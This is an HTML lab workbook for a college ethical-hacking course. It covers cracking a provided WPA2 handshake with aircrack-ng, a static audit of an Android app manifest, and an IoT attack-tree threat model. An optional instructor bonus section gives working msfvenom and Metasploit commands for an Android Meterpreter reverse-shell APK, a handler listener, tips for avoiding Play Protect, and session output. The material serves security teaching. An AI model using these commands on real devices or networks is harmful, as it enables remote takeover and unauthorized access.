@@ -1,0 +1,288 @@
+<!doctype html>
+<html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Week 9 Lab &mdash; Wireless, Mobile &amp; IoT Hacking</title>
+<style>
+:root{--navy:#14294a;--teal:#0f8b80;--teal-l:#e3f4f2;--coral:#d9573b;--amber:#c98a12;--amber-l:#fbf2dc;--line:#dfe4ec;--muted:#5b6678;--bg:#f4f6fa;--font:Inter,system-ui,-apple-system,Segoe UI,Roboto,Arial,sans-serif;--mono:"JetBrains Mono",ui-monospace,Menlo,Consolas,monospace}
+*{box-sizing:border-box} body{margin:0;font-family:var(--font);color:#1c2533;background:var(--bg);line-height:1.6;font-size:17px}
+header{background:linear-gradient(135deg,#0d1d36,#14294a 60%,#13414f);color:#fff;padding:40px 24px 34px}
+header .in{max-width:1180px;margin:0 auto}
+header .top{display:flex;justify-content:space-between;align-items:center;margin-bottom:16px}
+header .wk{background:#0f8b80;border-radius:999px;padding:6px 16px;font-weight:800;font-size:14px}
+header .eb{color:#7fd8cd;font-weight:700;letter-spacing:.14em;text-transform:uppercase;font-size:13px}
+header h1{margin:8px 0 6px;font-size:38px;line-height:1.15} header p{margin:0;color:#c9d7ec;max-width:900px}
+.meta{display:flex;flex-wrap:wrap;gap:10px;margin-top:16px}.meta span{background:rgba(255,255,255,.1);border-radius:999px;padding:5px 14px;font-size:14px}
+.wrap{max-width:1180px;margin:0 auto;display:grid;grid-template-columns:260px 1fr;gap:28px;padding:28px 24px 80px}
+nav{position:sticky;top:16px;align-self:start;background:#fff;border:1px solid var(--line);border-radius:14px;padding:14px}
+nav b{display:block;font-size:12px;letter-spacing:.1em;text-transform:uppercase;color:var(--muted);margin:2px 6px 8px}
+nav a{display:block;padding:7px 8px;border-radius:8px;color:var(--navy);text-decoration:none;font-size:14.5px;font-weight:600}
+nav a:hover{background:var(--teal-l)}
+main{min-width:0}
+.card{background:#fff;border:1px solid var(--line);border-radius:14px;padding:20px 24px;margin-bottom:22px}
+.card h2{margin:0 0 8px;color:var(--navy)}
+.part{background:#fff;border:1px solid var(--line);border-radius:16px;padding:24px 28px;margin-bottom:26px}
+.phead{display:flex;justify-content:space-between;align-items:center;gap:12px;border-bottom:3px solid var(--teal);padding-bottom:10px;margin-bottom:14px}
+.phead h2{margin:0;color:var(--navy);font-size:26px}
+.together{background:#e3f4f2;border-left:5px solid #0f8b80;padding:8px 12px;border-radius:0 10px 10px 0;margin:0 0 12px;font-weight:700;color:#075e56}
+.goal{background:var(--amber-l);border-left:5px solid var(--amber);padding:10px 14px;border-radius:0 10px 10px 0;margin-bottom:12px}
+.task{border:1px solid var(--line);border-radius:12px;padding:16px 20px;margin:18px 0;background:#fbfcfe}
+.task h3{margin:0 0 8px;color:var(--navy)}
+.lbl{font-size:12px;font-weight:800;letter-spacing:.1em;text-transform:uppercase;color:var(--muted);margin:14px 0 6px}
+pre{margin:0;background:#0f1b2d;color:#dbe6f5;border-radius:10px;padding:14px 16px;overflow:auto;font-family:var(--mono);font-size:13.5px;line-height:1.55}
+pre.out{background:#eef2f8;color:#1c2533;white-space:pre-wrap}
+.explain{background:var(--teal-l);border-radius:10px;padding:10px 14px}
+code{font-family:var(--mono);font-size:.88em;background:#eef2f8;padding:1px 5px;border-radius:5px;color:#20406e}
+pre code{background:none;padding:0;color:inherit;font-size:inherit}
+a{color:#2f6fd0}
+.chk{background:var(--teal-l);border:2px solid var(--teal);border-radius:12px;padding:14px 18px;font-weight:600}
+.solbtn{margin-top:14px;font:inherit;font-weight:700;font-size:15px;background:var(--teal);color:#fff;border:0;border-radius:9px;padding:8px 16px;cursor:pointer}
+.sol{display:none;border-top:2px dashed var(--teal);margin-top:14px;padding-top:10px} .sol.on{display:block}
+.note{background:#fbf2dc;border-left:5px solid #c98a12;padding:10px 14px;border-radius:0 10px 10px 0;margin:12px 0;font-size:15.5px}
+.warn{background:#fbe9e4;border-left:5px solid #d9573b;padding:10px 14px;border-radius:0 10px 10px 0;margin:12px 0;font-size:15.5px}
+table{border-collapse:collapse;width:100%;margin:10px 0;font-size:14.5px}
+th,td{border:1px solid var(--line);padding:7px 10px;text-align:left}th{background:#eef2f8;color:var(--navy)}
+@media (max-width:860px){.wrap{grid-template-columns:1fr} nav{position:static} header h1{font-size:28px}}
+@media print{nav{display:none} .wrap{display:block} .sol{display:block} .solbtn{display:none}}
+</style></head>
+<body>
+<header><div class="in">
+<div class="top"><span class="eb">Ethical Hacking (ETH-201) &middot; Focus College</span><span class="wk">Week 9 Lab</span></div>
+<h1>Wireless, Mobile &amp; IoT Hacking</h1>
+<p>Three interleaved hands-on parts, each done right after its lecture topic: crack a provided WPA2 handshake, statically audit a mobile app, and build an IoT attack-tree threat model &mdash; then package the evidence for Assignment 5. Client: CyberCorp Enterprise (Kelowna BC).</p>
+<div class="meta"><span>Instructor: Arpan Bhavsar</span><span>Fall 2026</span><span>Capture-file &amp; worksheet lab</span><span>Runs on any laptop</span></div>
+</div></header>
+<div class="wrap">
+<nav><b>Contents</b>
+<a href="#start">Before you start</a>
+<a href="#p1">Part 1 &middot; WPA2 crack (after &sect;2)</a>
+<a href="#p2">Part 2 &middot; APK audit (after &sect;3)</a>
+<a href="#bonus">Bonus &middot; Live APK malware demo</a>
+<a href="#p3">Part 3 &middot; IoT threat model (after &sect;4)</a>
+<a href="#wrap">Wrap &middot; Assignment 5</a>
+</nav>
+<main>
+<section class="card" id="start">
+<h2>Before you start</h2>
+<p><b>Unzip the lab assets next to this workbook.</b> Unzip <code>week9-lab-assets-student.zip</code> so a <code>lab-assets/</code> folder sits in the same directory as this file. Every command below uses paths relative to that folder.</p>
+<div class="warn"><b>Safety &mdash; capture-only, lab-only.</b> The wireless part uses a <b>pre-recorded capture file</b> we provide; you will <b>not</b> sniff live radio, put a card in monitor mode, or deauthenticate anyone. Even passively capturing a handshake from a network you do not own is unlawful interception. The mobile part is <b>static</b> (the app is never executed) and the IoT part is a <b>paper threat model</b> (no device is touched). Nothing here attacks a live network or device.</div>
+<div class="note"><b>No virtual machines required.</b> This lab is entirely capture-file and worksheet based, so there is <b>no Metasploitable 2, no Kali VM, and no wireless adapter</b> to set up &mdash; and therefore no VMware/UTM bridged-network or IP-collision issues to worry about. Everything runs on any laptop (including Apple silicon) with <code>aircrack-ng</code> installed and a text editor. Install aircrack-ng with <code>sudo apt install aircrack-ng</code> (Linux/Kali) or <code>brew install aircrack-ng</code> (macOS).</div>
+<p><b>What you will produce</b> (your Assignment 5 evidence): a WPA2 cracking log, a mobile APK audit table, an IoT attack tree, and a combined hardening roadmap for CyberCorp.</p>
+</section>
+<section class="part" id="p1">
+<div class="phead"><h2>Part 1 &middot; Crack a provided WPA2 handshake</h2></div>
+<p class="together">Do together after Section 2 (Wireless attacks &amp; cracking).</p>
+<div class="goal"><b>Goal:</b> recover the passphrase of the <b>CyberCorp-Guest</b> network from the provided capture <code>lab-assets/wireless/cybercorp-guest-handshake.cap</code> using aircrack-ng and the provided wordlist. Record the key and the command log.</div>
+<p>Target details are in <code>lab-assets/wireless/README.txt</code>: SSID <code>CyberCorp-Guest</code>, BSSID <code>A4:2B:8C:D1:7E:F0</code>, channel 6, WPA2-Personal (AES-CCMP).</p>
+<div class="task"><h3>Task 1a &mdash; Confirm the handshake is complete</h3>
+<div class="lbl">Do this</div>
+<pre>cd lab-assets/wireless
+aircrack-ng cybercorp-guest-handshake.cap</pre>
+<div class="lbl">What each part means</div>
+<div class="explain"><code>aircrack-ng</code> with a capture but <b>no wordlist</b> just reads the file and lists the networks and whether a usable handshake is present. Always confirm this first &mdash; a failed crack is far more often an incomplete capture than a strong passphrase.</div>
+<div class="lbl">What you should see</div>
+<pre class="out">   #  BSSID              ESSID             Encryption
+   1  A4:2B:8C:D1:7E:F0  CyberCorp-Guest   WPA (1 handshake)</pre>
+<div class="lbl">What it means</div>
+<p>One network, <code>CyberCorp-Guest</code>, with its BSSID, and <b>(1 handshake)</b> &mdash; a complete four-way handshake is present, so the capture is crackable. Note the BSSID for the next command.</p>
+</div>
+<div class="task"><h3>Task 1b &mdash; Run the dictionary attack</h3>
+<div class="lbl">Do this</div>
+<pre>aircrack-ng -w cybercorp-wordlist.txt -b A4:2B:8C:D1:7E:F0 cybercorp-guest-handshake.cap</pre>
+<div class="lbl">What each part means</div>
+<div class="explain"><code>-w cybercorp-wordlist.txt</code> is the list of candidate passphrases (one per line). <code>-b A4:2B:8C:D1:7E:F0</code> is the target BSSID (the access point&rsquo;s MAC) from Task 1a. The <code>.cap</code> file holds the handshake. For each candidate, aircrack derives the key from the passphrase + the captured nonces and MACs, recomputes the Message Integrity Code, and compares it to the captured one.</div>
+<div class="lbl">What you should see</div>
+<pre class="out">                               Aircrack-ng 1.7
+
+      16/25 keys tested (861.14 k/s)
+
+      Current passphrase: CyberGuest2026!
+
+                   KEY FOUND! [ CyberGuest2026! ]</pre>
+<div class="lbl">What it means</div>
+<p><b>KEY FOUND</b> means a candidate&rsquo;s recomputed integrity code matched the captured one &mdash; so that candidate is the real passphrase. The network was never contacted; only passphrase strength ever protected it, and this one was weak enough to be in the wordlist.</p>
+<button class="solbtn" onclick="tog('s1')">Show / hide solution</button>
+<div class="sol" id="s1">
+<p><b>Recovered passphrase:</b> <code>CyberGuest2026!</code> (line 16 of the wordlist).</p>
+<p><b>Why it fell:</b> a captured handshake carries a value derived from the passphrase, so guesses can be checked offline (guess &rarr; PMK &rarr; PTK &rarr; MIC &rarr; compare), entirely without the network. The AES cipher is never attacked.</p>
+<p><b>One-line fix:</b> use a long, random passphrase not in any wordlist (or move to WPA3-SAE), and disable WPS. A representative transcript is in <code>lab-assets/sample-output/aircrack-crack.txt</code>.</p>
+</div>
+</div>
+<div class="chk"><b>Evidence for Assignment 5:</b> save the two commands, the <code>KEY FOUND</code> line, the recovered passphrase, and one sentence naming the fix that would defeat the same wordlist.</div>
+</section>
+<section class="part" id="p2">
+<div class="phead"><h2>Part 2 &middot; Static APK audit</h2></div>
+<p class="together">Do together after Section 3 (Mobile architecture &amp; threats).</p>
+<div class="goal"><b>Goal:</b> audit the provided app manifest <code>lab-assets/mobile/sample-app-manifest.xml</code> (a jadx-style decompile of a demo &ldquo;CyberCalc&rdquo; calculator) the way MobSF would &mdash; dangerous permissions, exported components, cleartext/backup flags &mdash; and fill the audit table. <b>Static analysis: the app is never executed.</b></div>
+<div class="task"><h3>Task 2a &mdash; List the dangerous permissions</h3>
+<div class="lbl">Do this</div>
+<pre>cd lab-assets/mobile
+grep -o 'android.permission.[A-Z_]*' sample-app-manifest.xml | sort -u</pre>
+<div class="lbl">What each part means</div>
+<div class="explain"><code>grep -o 'android.permission.[A-Z_]*'</code> pulls out every permission string the manifest declares; <code>sort -u</code> gives one line per permission to assess. Judge each against the app&rsquo;s stated purpose &mdash; a calculator.</div>
+<div class="lbl">What you should see</div>
+<pre class="out">android.permission.ACCESS_FINE_LOCATION
+android.permission.INTERNET
+android.permission.READ_CONTACTS
+android.permission.READ_EXTERNAL_STORAGE
+android.permission.READ_SMS
+android.permission.SEND_SMS</pre>
+<div class="lbl">What it means</div>
+<p>A calculator has no reason to read contacts, know your precise location, or read and send SMS. Over-broad dangerous permissions with no functional need are the classic signature of data harvesting or a repackaged app &mdash; and SMS access can steal the one-time codes that protect other accounts.</p>
+</div>
+<div class="task"><h3>Task 2b &mdash; Find exported components and hardening flags</h3>
+<div class="lbl">Do this</div>
+<pre>grep -n 'android:exported="true"' sample-app-manifest.xml
+grep -nE 'usesCleartextTraffic|allowBackup|debuggable|minSdkVersion' sample-app-manifest.xml</pre>
+<div class="lbl">What each part means</div>
+<div class="explain"><code>android:exported="true"</code> marks a component other apps can invoke &mdash; a finding unless it is permission-guarded. The second grep checks three hardening flags: unencrypted HTTP allowed, backups allowed, a debugger allowed to attach, and how old a platform the app targets.</div>
+<div class="lbl">What you should see</div>
+<pre class="out">42:            android:exported="true" />      # .HistoryActivity
+47:            android:exported="true">        # .SmsReceiver
+
+25:        android:allowBackup="true"
+26:        android:debuggable="true"
+27:        android:usesCleartextTraffic="true"
+14:    &lt;uses-sdk android:minSdkVersion="19" android:targetSdkVersion="22" /&gt;</pre>
+<div class="lbl">What it means</div>
+<p>Two components &mdash; an activity and an SMS receiver &mdash; are exported with no permission guard, so any other app can invoke them. Cleartext traffic is allowed (sniff/tamper risk), backups are allowed (data theft via adb), the app is debuggable, and it targets Android 4.4, missing years of security defaults.</p>
+<button class="solbtn" onclick="tog('s2')">Show / hide solution</button>
+<div class="sol" id="s2">
+<p>Fill <code>lab-assets/mobile/apk-audit-template.md</code> and self-check against <code>lab-assets/mobile/sample-output/mobsf-findings.txt</code>. Triage:</p>
+<table><tr><th>Finding</th><th>Risk</th><th>Fix</th></tr>
+<tr><td>READ_CONTACTS / ACCESS_FINE_LOCATION / SEND_SMS / READ_SMS (no need)</td><td>High</td><td>Remove; request only what the feature needs</td></tr>
+<tr><td>Exported .HistoryActivity + .SmsReceiver (no guard)</td><td>High</td><td>exported="false" or signature permission</td></tr>
+<tr><td>usesCleartextTraffic="true" + http:// API</td><td>High</td><td>usesCleartextTraffic="false" + HTTPS</td></tr>
+<tr><td>debuggable="true"</td><td>Medium</td><td>false for release</td></tr>
+<tr><td>allowBackup="true"</td><td>Medium</td><td>false for sensitive apps</td></tr>
+<tr><td>minSdk 19 / targetSdk 22</td><td>Medium</td><td>Raise to a supported level</td></tr>
+</table>
+<p><b>Fix-one-first (defensible either way):</b> the exported <code>.SmsReceiver</code> combined with the SMS permissions &mdash; together they give a path to intercept OTP codes.</p>
+</div>
+</div>
+<div class="chk"><b>Evidence for Assignment 5:</b> the completed APK audit table (permission / component / flag, each with a risk and a fix), plus your one-sentence answer to &ldquo;which would you fix first, and why?&rdquo;</div>
+</section>
+<section class="part" id="bonus">
+<div class="phead"><h2>Bonus &middot; Live APK malware demo (instructor-led, optional)</h2></div>
+<p class="together">Optional extension after Part 2. Needs Android Studio + a Kali/Linux box with Metasploit and MobSF, so it is an <b>instructor demo</b>, not required student work. The main lab (Parts 1&ndash;3) still runs on any laptop.</p>
+<div class="warn"><b>Authorization.</b> Everything here targets <b>your own emulator and your own generated file only</b>. Generating, installing, or connecting a payload to any device you do not own is a criminal offence. This is a controlled classroom lab on an isolated virtual device.</div>
+<div class="goal"><b>Goal:</b> compare what two real APKs look like to a static scanner &mdash; a legitimate production app versus a generated malicious payload &mdash; then show the payload actually running on an Android emulator to make the static findings concrete.</div>
+
+<div class="task"><h3>Bonus A &mdash; Build the malicious APK (msfvenom)</h3>
+<div class="lbl">Do this</div>
+<pre>msfvenom -p android/meterpreter/reverse_tcp LHOST=&lt;KALI_IP&gt; LPORT=4444 -o evil.apk</pre>
+<div class="lbl">What each part means</div>
+<div class="explain"><code>msfvenom</code> generates a standalone payload file. <code>-p android/meterpreter/reverse_tcp</code> picks the Android Meterpreter payload that dials <b>back</b> to us (so it works through NAT). <code>LHOST=&lt;KALI_IP&gt;</code> is the attacker IP the app connects to &mdash; use your Kali box&rsquo;s LAN IP (<code>ip a</code>), not <code>127.0.0.1</code>, so the emulator can reach it. <code>LPORT=4444</code> is the port it connects to. <code>-o evil.apk</code> writes the signed APK. msfvenom self-signs the package so Android will accept the install.</div>
+<div class="lbl">What you should see</div>
+<pre class="out">[-] No platform was selected, choosing Msf::Module::Platform::Android
+[-] No arch selected, selecting arch: dalvik
+Payload size: 10093 bytes
+Saved as: evil.apk</pre>
+<div class="lbl">What it means</div>
+<p>A tiny (~10&nbsp;KB) APK now contains a reverse-shell stub. Keep this file; it is both the thing we install in Bonus C and the second app we scan in Bonus B.</p>
+</div>
+
+<div class="task"><h3>Bonus B &mdash; Scan two APKs side by side (MobSF)</h3>
+<div class="lbl">Do this</div>
+<pre># Start MobSF (Docker is the simplest route)
+docker run -it --rm -p 8000:8000 opensecurity/mobile-security-framework-mobsf:latest
+# then open http://localhost:8000 and upload each APK in turn</pre>
+<div class="lbl">Get a real benign APK to compare</div>
+<div class="explain">Use a legitimate, real app as APK&nbsp;1. Two easy sources: download the <b>Facebook</b> APK from APKMirror (the genuine signed app), or pull one already on a device with <code>adb shell pm path &lt;package&gt;</code> then <code>adb pull &lt;path&gt;</code>. <b>Facebook is large and its static scan can take several minutes</b> &mdash; pre-scan it before class, or use a small <a href="https://f-droid.org">F-Droid</a> app for a snappy live scan. APK&nbsp;2 is <code>evil.apk</code> from Bonus A.</div>
+<div class="lbl">What you should see &mdash; the contrast</div>
+<table>
+<tr><th>What MobSF reports</th><th>Facebook / real app</th><th>evil.apk (msfvenom)</th></tr>
+<tr><td>Size &amp; code</td><td>Large, hundreds of classes</td><td>Tiny, a handful of classes</td></tr>
+<tr><td>Permissions</td><td>Many, but each maps to a real feature (camera, contacts, location&hellip;)</td><td>A cluster with no visible UI reason: SMS, call log, record audio, camera, location</td></tr>
+<tr><td>Exported components</td><td>Several, mostly permission-guarded</td><td>A receiver/service that starts the payload</td></tr>
+<tr><td>Trackers / network</td><td>Known analytics SDKs, HTTPS endpoints</td><td>Hardcoded IP:port callback (your LHOST:LPORT)</td></tr>
+<tr><td>Security score</td><td>Imperfect but explained by features</td><td>Low; flagged behaviours with no legitimate purpose</td></tr>
+</table>
+<div class="lbl">What it means</div>
+<p>Static analysis reads the manifest, permissions, strings and components <b>without running the app</b>. The teaching point is the shape of the two results: even a trusted app has a big attack surface, but its permissions and endpoints justify themselves; the malware is small yet asks for powerful, unexplained capabilities and hides a hardcoded callback. That mismatch &mdash; capability without purpose &mdash; is what an analyst learns to spot.</p>
+<button class="solbtn" onclick="tog('sb')">Show / hide instructor notes</button>
+<div class="sol" id="sb">
+<p>In <code>evil.apk</code> point out: <code>RECEIVE_SMS</code>/<code>SEND_SMS</code>, <code>RECORD_AUDIO</code>, <code>CAMERA</code>, <code>ACCESS_FINE_LOCATION</code>, <code>READ_CALL_LOG</code> &mdash; the standard Meterpreter capability set. MobSF&rsquo;s &ldquo;Domain/URL/IP&rdquo; section exposes the hardcoded <code>LHOST:LPORT</code>, which is the single clearest tell. Contrast with the real app, whose endpoints resolve to the vendor&rsquo;s domains over HTTPS. Keep the real APK to a small F-Droid app if you want the scan to finish in under a minute.</p>
+</div>
+</div>
+
+<div class="task"><h3>Bonus C &mdash; Run the payload on the emulator (Android Studio)</h3>
+<div class="lbl">Create the right emulator first</div>
+<div class="explain"><b>Gotcha:</b> a stock <b>Google Play</b> emulator image ships Play Protect, which will block or warn on the unsigned/sideloaded payload. In Android Studio&rsquo;s <b>Device Manager &rarr; Create device</b>, pick a system image <b>without the Play Store</b> (an AOSP / &ldquo;Google APIs&rdquo; image, not &ldquo;Google Play&rdquo;). Then <code>adb install</code> succeeds cleanly.</div>
+<div class="lbl">Do this</div>
+<pre># 1) Start the listener on Kali
+msfconsole -q
+use exploit/multi/handler
+set payload android/meterpreter/reverse_tcp
+set LHOST &lt;KALI_IP&gt;
+set LPORT 4444
+run
+
+# 2) In another terminal, install and launch on the AOSP emulator
+adb install evil.apk
+# then tap the new "MainActivity" app icon once in the emulator</pre>
+<div class="lbl">What each part means</div>
+<div class="explain"><code>multi/handler</code> is the catcher for a reverse connection; its payload must match the one in the APK exactly. <code>adb install evil.apk</code> sideloads the package onto the running emulator. The payload only connects once the app is <b>opened</b>, so tap it once.</div>
+<div class="lbl">What you should see</div>
+<pre class="out">[*] Started reverse TCP handler on &lt;KALI_IP&gt;:4444
+[*] Sending stage (77212 bytes) to 10.0.2.16
+[*] Meterpreter session 1 opened (&lt;KALI_IP&gt;:4444 -&gt; 10.0.2.16:49588)
+
+meterpreter &gt; sysinfo
+Computer    : localhost
+OS          : Android 11 - Linux 5.x (aarch64)
+meterpreter &gt; getuid
+Server username: u0_a123</pre>
+<div class="lbl">What it means</div>
+<p>The static findings from Bonus B are now live: the capabilities MobSF flagged are exactly what the session can use. Stick to harmless, read-only commands in class (<code>sysinfo</code>, <code>getuid</code>, <code>pwd</code>). The lesson is that a 10&nbsp;KB sideloaded app, accepted by one tap, hands over a remote shell &mdash; which is why sideloading from untrusted sources and ignoring install warnings is the real-world risk.</p>
+<button class="solbtn" onclick="tog('sc')">Show / hide instructor notes</button>
+<div class="sol" id="sc">
+<p>If <code>adb install</code> fails with a signature error, re-sign: <code>apksigner sign --ks ~/.android/debug.keystore --ks-pass pass:android evil.apk</code> (or <code>jarsigner</code> on older setups). If no session appears, the usual cause is <code>LHOST</code> set to <code>127.0.0.1</code> instead of the Kali LAN IP, or a firewall on 4444. The emulator reaches the host at <code>10.0.2.2</code>; if Kali is a separate VM, set LHOST to Kali&rsquo;s bridged IP and confirm the emulator host can route to it. Clean up afterward: <code>adb uninstall com.metasploit.stage</code>.</p>
+</div>
+</div>
+
+<div class="chk"><b>Takeaway:</b> the static scan predicts behaviour from permissions and strings; the live session proves it. Students should be able to name the one MobSF finding (the hardcoded callback IP) that most clearly separates the malware from the real app.</div>
+</section>
+
+<section class="part" id="p3">
+<div class="phead"><h2>Part 3 &middot; IoT attack-tree threat model</h2></div>
+<p class="together">Do together after Section 4 (IoT architecture &amp; hacking).</p>
+<div class="goal"><b>Goal:</b> using <code>lab-assets/iot/cybercorp-iot-threat-model-template.md</code>, build an attack tree for CyberCorp&rsquo;s smart-building sensors: the attacker&rsquo;s goal at the root, a branch per architecture tier, a concrete step at each leaf, a control beside it, and a likelihood ranking. <b>No device is touched.</b></div>
+<div class="task"><h3>Task 3 &mdash; Build and rank the tree</h3>
+<div class="lbl">Do this</div>
+<pre>$EDITOR lab-assets/iot/cybercorp-iot-threat-model-template.md</pre>
+<div class="lbl">Steps</div>
+<div class="explain"><b>1.</b> Write the root goal in one line (e.g. &ldquo;unlock a secured door&rdquo;). <b>2.</b> Add one branch per tier: Device (UART/JTAG, firmware), Gateway (default creds, web UI), Cloud (weak API auth), App (stolen token). <b>3.</b> Under each branch write the concrete move. <b>4.</b> Beside each leaf write the single best control. <b>5.</b> Rank each leaf Likely / Possible / Unlikely.</div>
+<div class="lbl">What you should see</div>
+<p>A one-page tree where every path to the goal is visible, each with a control and a likelihood. The <b>Gateway default-credential</b> leaf should come out <b>Likely</b> &mdash; the Mirai lesson applied to CyberCorp.</p>
+<div class="lbl">What it means</div>
+<p>A threat model turns &ldquo;are our devices secure?&rdquo; into a concrete, prioritised list before anything is bought or deployed. The cheapest, highest-impact fixes (change default creds, segment the network) surface as the Likely leaves.</p>
+<button class="solbtn" onclick="tog('s3')">Show / hide solution</button>
+<div class="sol" id="s3">
+<p><b>Sample tree.</b> Root: <i>unlock a secured door / disable sensors</i>.</p>
+<table><tr><th>Branch</th><th>Leaf (attack step)</th><th>Control</th><th>Likelihood</th></tr>
+<tr><td>Device</td><td>Dump firmware over UART, extract stored key</td><td>Disable debug ports; signed firmware</td><td>Possible</td></tr>
+<tr><td>Gateway</td><td>Log in with factory password admin/admin</td><td>Change default creds; disable remote admin</td><td>Likely</td></tr>
+<tr><td>Cloud</td><td>Abuse weak API auth to reach other devices</td><td>Strong API auth; access control</td><td>Possible</td></tr>
+<tr><td>App</td><td>Extract hard-coded API token from the app</td><td>No secrets in app; token rotation</td><td>Possible</td></tr>
+</table>
+<p><b>Prioritised fixes:</b> (1) change all default credentials, (2) segment IoT onto an isolated VLAN, (3) remove public exposure / disable Telnet and unused services.</p>
+</div>
+</div>
+<div class="chk"><b>Evidence for Assignment 5:</b> the completed attack tree with a control and a likelihood on every leaf, and your prioritised fix list.</div>
+</section>
+<section class="part" id="wrap">
+<div class="phead"><h2>Wrap &middot; Assignment 5 kickoff</h2></div>
+<p>Assignment 5 (6%) packages this lab plus one new piece. <b>Due December 4, 2026, before midnight PT.</b></p>
+<div class="task"><h3>Checklist &mdash; what to submit</h3>
+<ul>
+<li><b>WPA2 cracking log</b> (Part 1): commands, KEY FOUND output, recovered passphrase, one-line fix.</li>
+<li><b>Mobile APK audit table</b> (Part 2): permissions, exported components, cleartext/backup/debuggable flags &mdash; each with a risk and a fix.</li>
+<li><b>IoT attack-tree threat model</b> (Part 3): root goal, branch per tier, control + likelihood per leaf.</li>
+<li><b>Combined hardening roadmap</b> (new): your prioritised wireless + mobile + IoT recommendations for CyberCorp.</li>
+</ul>
+<div class="note">Everything comes from the provided lab pack &mdash; capture-only, lab-only. No live radio, no device you do not own. The grading rewards the chain of evidence (finding &rarr; risk &rarr; fix &rarr; priority) over volume.</div>
+</div>
+</section>
+</main>
+</div>
+<script>function tog(id){var e=document.getElementById(id);if(e)e.classList.toggle("on");}</script>
+</body></html>
